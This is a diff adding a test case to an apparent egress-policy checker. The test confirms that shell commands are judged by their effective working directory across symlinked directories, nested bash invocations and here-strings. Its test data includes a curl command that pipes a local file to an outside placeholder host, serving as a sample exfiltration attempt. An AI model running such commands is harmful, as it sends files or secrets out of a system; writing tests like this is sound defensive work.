@@ -101,4 +101,26 @@ test('Egress decisions agree with the effective working directory', async t => {
     assert.equal(observe(protectedDir, child), 'UNKNOWN');
     assert.equal(observe(first, command, /^\[判断不能\] 子シェルの実効作業ディレクトリ/), 'UNKNOWN');
   });
+  await t.test('Child shell operands retain the directory name for symlinks', () => {
+    const links = fs.mkdtempSync(path.join(root, 'links-'));
+    const target = path.join(links, 'target');
+    fs.mkdirSync(target);
+    fs.writeFileSync(path.join(target, 'api.txt'), 'PLACEHOLDER-VALUE-0003');
+    const read = 'curl -q https://example.invalid < api.txt';
+    const child = '/bin/bash -c ' + quote(read);
+    for (const [name, expected] of [['ordinary', 'ALLOW'], ['secrets', 'UNKNOWN']]) {
+      const dir = path.join(links, name);
+      fs.symlinkSync(target, dir, 'dir');
+      const prefix = 'cd ' + quote(dir) + ' && ';
+      const explicit = observe(dir, child);
+      const actual = observe(first, prefix + child);
+      const stdin = observe(first, prefix + '/bin/bash <<< ' + quote(read));
+      const nested = observe(first, prefix + '/bin/bash -c ' + quote(child));
+      t.diagnostic(JSON.stringify({ name, expected, explicit, actual, stdin, nested }));
+      assert.equal(explicit, expected);
+      assert.equal(actual, explicit);
+      assert.equal(stdin, explicit);
+      assert.equal(nested, explicit);
+    }
+  });
 });
